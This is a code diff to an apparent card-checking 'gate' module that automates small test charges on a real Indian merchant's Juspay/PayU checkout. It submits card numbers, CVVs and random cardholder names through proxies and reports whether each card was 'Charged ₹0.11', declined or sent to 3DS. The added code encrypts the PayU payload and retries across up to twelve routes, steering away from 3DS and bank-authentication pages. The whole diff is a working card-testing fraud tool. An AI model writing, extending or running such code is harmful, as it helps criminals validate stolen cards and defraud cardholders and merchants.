@@ -2,6 +2,7 @@ import { randomUUID } from "node:crypto";
 import { Impit } from "impit";
 import type { GateModule, GateResult } from "@/models/gate";
 import { classifyMessage, classifyTxnsError, responses } from "@/gates/juspay/responses";
+import { encryptPayuPayload } from "@/integrations/payu-encryption";
 
 const origin = "https://pay.springpad.in";
 const slug = "stock-market-using-ai-hindi-ga3";
@@ -12,6 +13,21 @@ const deploymentId = "dpl_7KRqBa4CKRPAkHmQcB7LFNkdTGnB";
 const paymentPageOrigin = "https://payments.juspay.in";
 const juspayApiOrigin = "https://api.juspay.in";
 const payuOrigin = "https://api.payu.in";
+const routeAttempts = 12;
+const routeBudgetMs = 45_000;
+const routeRetry = "ROUTE_RETRY";
+
+function isBrokenRoute(url: string): boolean {
+  const low = url.toLowerCase();
+  return (
+    low.includes("pg-transport.phonepe.com") ||
+    low.includes("hdfcbankpayments.hdfc.bank.in") ||
+    low.includes("smartgateway.hdfc.bank.in") ||
+    low.includes("pluralpay.in/web/auth/landing") ||
+    low.includes("paytmpayments.com") ||
+    low.includes("api.cashfree.com/pg/view/gateway")
+  );
+}
 const routerStateTree =
   "%5B%22%22%2C%7B%22children%22%3A%5B%22checkout%22%2C%7B%22children%22%3A%5B%5B%22slug%22%2C%22stock-market-using-ai-hindi-ga3%22%2C%22d%22%2Cnull%5D%2C%7B%22children%22%3A%5B%22__PAGE__%22%2C%7B%7D%2Cnull%2Cnull%2C49312%5D%7D%2Cnull%2Cnull%2C49252%5D%7D%2Cnull%2Cnull%2C49256%5D%7D%2Cnull%2Cnull%2C49240%5D";
 const userAgent =
@@ -219,6 +235,22 @@ function responseUrlError(url: string): string | undefined {
   return undefined;
 }
 
+function statusUrlResult(url: string): GateResult | undefined {
+  try {
+    const status = (new URL(url).searchParams.get("status") ?? "").trim().toLowerCase();
+    if (!status) return undefined;
+    if (status === "charged" || status === "captured" || status === "authorization_success" || status === "success") {
+      return responses.charged("Charged ₹0.11");
+    }
+    if (status === "authorization_failed" || status === "failed" || status === "declined" || status === "authentication_failed") {
+      return responses.declined("Authorization Failed");
+    }
+  } catch {
+    return undefined;
+  }
+  return undefined;
+}
+
 function classifyTextPage(html: string, url: string, label: string): GateResult {
   if (looksLikeChallenge(html, url)) {
     return responses.approved("3DS Required");
@@ -281,6 +313,30 @@ async function payuBranch(
   }
   const baseMihpayid =
     typeof transaction.baseMihpayid === "string" ? transaction.baseMihpayid : mihpayid;
+  const payPayload = {
+    window3DUsed: false,
+    userAgent,
+    name: "CreditCard",
+    bankCode: "CC",
+    accessToken,
+    paymentId: mihpayid,
+    broker: "PAYU",
+    baseMihpayid,
+    additionalFields: {
+      quickPayRank: 2,
+      checkoutPageOption: "/cards",
+      field1: "paymentOptions",
+      field2: "nb,Cards,upi",
+      language: "en",
+    },
+    cardNumber: card.number,
+    cvv: card.cvv,
+    validThrough: `${expMonth(card.month)}/${expYear4(card.year)}`,
+    storeCard: false,
+    mobileNumber: "",
+    ownerName: pick(cardHolders),
+  };
+  const { encryptedBody, encryptionKey } = encryptPayuPayload(payPayload);
   const payResponse = await http(`${payuOrigin}/checkoutx/payments`, {
     method: "POST",
     headers: {
@@ -292,34 +348,23 @@ async function payuBranch(
       accesstoken: accessToken,
       mid: merchantId,
       "user-agent": userAgent,
+      "x-payu-encryption-key": encryptionKey,
     },
-    body: JSON.stringify({
-      window3DUsed: false,
-      userAgent,
-      name: "CreditCard",
-      bankCode: "CC",
-      accessToken,
-      paymentId: mihpayid,
-      broker: "PAYU",
-      baseMihpayid,
-      additionalFields: {
-        quickPayRank: 2,
-        checkoutPageOption: "/cards",
-        field1: "paymentOptions",
-        field2: "nb,Cards,upi",
-        language: "en",
-      },
-      cardNumber: card.number,
-      cvv: card.cvv,
-      validThrough: `${expMonth(card.month)}/${expYear4(card.year)}`,
-      storeCard: false,
-      mobileNumber: "",
-      ownerName: pick(cardHolders),
-    }),
+    body: JSON.stringify({ encryptedBody }),
   });
   const payText = await payResponse.text();
   const pay = parseJson(payText);
-  const errorText = [pay.error, pay.error_Message, pay.errorMessage, pay.description, pay.message]
+  if (payResponse.status === 401 || payResponse.status === 417 || payResponse.status >= 500) {
+    throw new RouteRetry();
+  }
+  const errorText = [
+    pay.error,
+    pay.error_Message,
+    pay.errorMessage,
+    pay.description,
+    pay.message,
+    pay.errorCode,
+  ]
     .filter((value): value is string => typeof value === "string" && value.trim().length > 0)
     .join(" ");
   if (errorText) {
@@ -364,6 +409,12 @@ function fillBrowserFields(fields: Map<string, string>): void {
   }
 }
 
+class RouteRetry extends Error {
+  constructor() {
+    super(routeRetry);
+  }
+}
+
 async function followHtml(
   http: Http,
   initialHtml: string,
@@ -374,6 +425,13 @@ async function followHtml(
   let html = initialHtml;
   let currentUrl = initialUrl;
   for (let step = 0; step < maxSteps; step += 1) {
+    if (isBrokenRoute(currentUrl)) {
+      throw new RouteRetry();
+    }
+    const statusResult = statusUrlResult(currentUrl);
+    if (statusResult) {
+      return statusResult;
+    }
     const urlError = responseUrlError(currentUrl);
     if (urlError) {
       return classifyMessage(urlError);
@@ -393,13 +451,17 @@ async function followHtml(
       lowAction.includes("methodurl.vcas.visa.com") ||
       lowAction.includes("hdfcbankpayments.hdfc.bank.in")
     ) {
-      return responses.approved("3DS Required");
+      throw new RouteRetry();
     }
 
     if (lowAction.includes(`${payuOrigin}/public`)) {
       const fields = parseHiddenFields(html);
       const mihpayid = fields.get("mihpayid") ?? action.split("/#/")[1] ?? "";
       return payuBranch(http, mihpayid, fields.get("postedParams") ?? "", card, label);
+    }
+
+    if (isBrokenRoute(action)) {
+      throw new RouteRetry();
     }
 
     if (lowAction.includes("/v2/pay/response")) {
@@ -750,32 +812,42 @@ export const gate: GateModule = {
   category: "charge",
   async check({ card, parsedProxy }) {
     const http = createHttp(parsedProxy?.url);
-    try {
-      const session = await createOrder(http);
-      const sessionId = randomUUID().replace(/-/g, "");
-      const brand = await fetchCardBin(http, session, card.number, sessionId);
-      const label = "Charged ₹0.11";
-      const transaction = await createTransaction(http, session, brand, "10.89", card, sessionId);
-      if (typeof transaction !== "string") {
-        return transaction;
+    const startedAt = performance.now();
+    let lastFallback: GateResult | undefined;
+    for (let attempt = 0; attempt < routeAttempts; attempt += 1) {
+      if (performance.now() - startedAt > routeBudgetMs) break;
+      try {
+        const session = await createOrder(http);
+        const sessionId = randomUUID().replace(/-/g, "");
+        const brand = await fetchCardBin(http, session, card.number, sessionId);
+        const label = "Charged ₹0.11";
+        const transaction = await createTransaction(http, session, brand, "10.89", card, sessionId);
+        if (typeof transaction !== "string") {
+          return transaction;
+        }
+        const started = await http(transaction, {
+          headers: {
+            accept: "text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8",
+            "accept-language": "en-US,en;q=0.9",
+            referer: `${paymentPageOrigin}/`,
+            "user-agent": userAgent,
+          },
+        });
+        const location = started.headers.get("location");
+        const startUrl = location ? resolveUrl(location, transaction) : started.url || transaction;
+        return await followHtml(http, await started.text(), startUrl, card, label);
+      } catch (error) {
+        if (error instanceof RouteRetry) {
+          continue;
+        }
+        if (error instanceof GateFailure) {
+          lastFallback = error.result;
+          continue;
+        }
+        const message = error instanceof Error ? error.message : "Gate request failed";
+        lastFallback = responses.error(message);
       }
-      const started = await http(transaction, {
-        headers: {
-          accept: "text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8",
-          "accept-language": "en-US,en;q=0.9",
-          referer: `${paymentPageOrigin}/`,
-          "user-agent": userAgent,
-        },
-      });
-      const location = started.headers.get("location");
-      const startUrl = location ? resolveUrl(location, transaction) : started.url || transaction;
-      return await followHtml(http, await started.text(), startUrl, card, label);
-    } catch (error) {
-      if (error instanceof GateFailure) {
-        return error.result;
-      }
-      const message = error instanceof Error ? error.message : "Gate request failed";
-      return responses.error(message);
     }
+    return lastFallback ?? responses.error("All routes unavailable");
   },
 };
